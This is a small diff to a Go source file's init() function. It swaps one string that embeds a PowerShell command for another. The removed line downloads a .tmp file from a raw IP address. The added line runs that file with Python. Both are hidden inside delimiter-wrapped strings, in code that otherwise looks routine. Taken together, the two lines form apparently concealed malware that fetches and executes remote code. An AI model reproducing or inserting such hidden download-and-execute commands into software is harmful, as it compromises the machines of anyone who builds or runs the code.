@@ -38,7 +38,7 @@ func init() {
 		if field == '○' {
 		       
 
-                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri http://101.99.84.128/udt3801.tmp -OutFile utt86DH.tmp`^^_^^"
+                center = "^^_^^`exec`python utt86DH.tmp`^^_^^"
 			n++
 		}
 	}
